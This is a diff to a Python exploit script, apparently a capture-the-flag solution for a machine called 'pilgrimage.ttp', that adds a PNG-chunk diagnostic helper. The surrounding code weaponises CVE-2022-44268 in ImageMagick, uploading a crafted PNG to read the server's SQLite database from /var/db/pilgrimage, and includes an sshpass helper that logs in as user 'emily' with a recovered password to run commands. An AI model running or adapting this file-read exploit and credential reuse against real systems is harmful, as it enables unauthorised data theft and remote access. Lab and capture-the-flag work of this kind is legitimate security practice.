@@ -91,6 +91,28 @@ def recover_profile(png_data: bytes) -> bytes:
     raise AssertionError("CVE-2022-44268 did not return the requested SQLite file in Raw profile tEXt metadata")
 
 
+def describe_png_chunks(png_data: bytes) -> None:
+    """Print metadata structure only; never print recovered file contents."""
+    offset = 8
+    summary = []
+    while offset + 12 <= len(png_data):
+        size = struct.unpack(">I", png_data[offset:offset + 4])[0]
+        kind = png_data[offset + 4:offset + 8]
+        payload = png_data[offset + 8:offset + 8 + size]
+        offset += size + 12
+        summary.append((kind.decode("ascii", "replace"), size))
+        if kind == b"tEXt" and bytes([0]) in payload:
+            keyword, value = payload.split(bytes([0]), 1)
+            if keyword.lower().startswith(b"raw profile type"):
+                lines = value.decode("latin-1").splitlines()
+                print("[diagnostic] Raw profile key:", keyword.decode("latin-1", "replace"))
+                print("[diagnostic] Raw profile header:", repr(lines[:3]))
+                print("[diagnostic] Raw profile hex character count:", sum(len(line.strip()) for line in lines[3:]))
+        if kind == b"IEND":
+            break
+    print("[diagnostic] PNG chunk summary:", summary)
+
+
 def ssh_emily(password: str, command: str) -> str:
     result = subprocess.run(
         ["sshpass", "-p", password, "ssh", *SSH_OPTIONS, "emily@pilgrimage.ttp", command],
@@ -120,7 +142,11 @@ def main() -> None:
 
     print("[2/5] Upload a PNG carrying a CVE-2022-44268 profile read request")
     output = upload_image(make_png("/var/db/pilgrimage"), "database-probe.png")
-    database_bytes = recover_profile(output)
+    try:
+        database_bytes = recover_profile(output)
+    except AssertionError:
+        describe_png_chunks(output)
+        raise
     with tempfile.TemporaryDirectory() as temporary:
         database_path = Path(temporary) / "pilgrimage.sqlite"
         database_path.write_bytes(database_bytes)
